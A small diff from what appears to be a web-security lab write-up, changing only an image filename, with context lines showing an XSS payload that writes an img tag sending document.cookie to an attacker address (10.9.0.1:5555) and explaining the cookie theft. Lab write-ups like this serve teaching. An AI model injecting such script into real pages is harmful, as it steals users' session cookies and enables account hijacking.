@@ -56,7 +56,7 @@ document.write('<img src="http://10.9.0.1:5555?c='
                + escape(document.cookie) + '">');
 </script>`
 
-![task3_img1](./uploads/lb7_tsk3_2.png)
+![task3_img1](./uploads/lb7_tsk3_1.png)
 
 This causes the victim’s browser to automatically issue a GET request to the attacker’s machine, embedding the cookies inside the request URL.
 
